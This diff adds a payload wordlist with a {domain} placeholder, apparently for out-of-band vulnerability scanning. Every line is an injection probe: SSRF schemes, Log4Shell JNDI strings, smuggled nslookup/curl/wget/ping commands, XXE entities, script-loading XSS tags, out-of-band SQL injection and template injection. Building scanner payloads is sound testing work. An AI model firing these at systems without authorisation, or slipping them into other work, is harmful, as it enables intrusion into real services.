@@ -1,0 +1,39 @@
+http://{domain}/
+https://{domain}/
+//{domain}/
+{domain}
+ftp://{domain}/
+file://{domain}/share
+\\{domain}\share
+gopher://{domain}:80/_probe
+dict://{domain}:80/
+ldap://{domain}/a
+probe@{domain}
+${jndi:ldap://{domain}/a}
+${jndi:dns://{domain}/a}
+${jndi:rmi://{domain}/a}
+;nslookup {domain}
+|nslookup {domain}
+||nslookup {domain}
+&&nslookup {domain}
+`nslookup {domain}`
+$(nslookup {domain})
+;curl http://{domain}/
+|curl http://{domain}/
+$(curl http://{domain}/)
+;wget http://{domain}/
+|ping -c 1 {domain}
+& ping -n 1 {domain}
+<?xml version="1.0"?><!DOCTYPE x SYSTEM "http://{domain}/x.dtd"><x/>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY % y SYSTEM "http://{domain}/y">%y;]><x/>
+<xi:include xmlns:xi="http://www.w3.org/2001/XInclude" href="http://{domain}/"/>
+<img src=http://{domain}/>
+<script src=//{domain}/x.js></script>
+"><script src=//{domain}/x.js></script>
+<link rel=stylesheet href=//{domain}/x.css>
+<iframe src=http://{domain}/></iframe>
+' UNION SELECT LOAD_FILE(CONCAT('\\\\','{domain}','\\a'))-- -
+'; EXEC master..xp_dirtree '\\{domain}\a'-- -
+' UNION SELECT UTL_HTTP.REQUEST('http://{domain}/') FROM dual-- -
+'; COPY (SELECT '') TO PROGRAM 'nslookup {domain}'-- -
+{{range.constructor("return require('dns').lookup('{domain}')")()}}
